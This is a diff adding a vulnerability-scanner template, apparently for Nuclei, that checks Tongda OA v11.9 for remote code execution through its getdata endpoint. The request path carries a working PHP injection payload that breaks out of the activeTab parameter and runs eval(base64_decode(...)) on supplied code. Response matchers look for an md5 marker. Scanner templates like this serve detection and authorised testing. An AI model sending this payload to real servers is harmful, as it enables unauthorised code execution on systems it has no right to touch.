@@ -1,0 +1,23 @@
+id: tongda-getdata-rce
+info:
+  name: Tongda OA v11.9 getadata - Remote Code Execution
+  severity: critical
+  tags:
+  - tongda
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/general/appbuilder/web/portal/gateway/getdata?activeTab=%E5%27%19,1%3D%3Eeval(base64_decode(%22{{base64(payload)}}%22)))%3B/*&id=19&module=Carouselimage'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '{{md5(num)}}'
+    - pagelimit
+  - type: status
+    status:
+    - 200
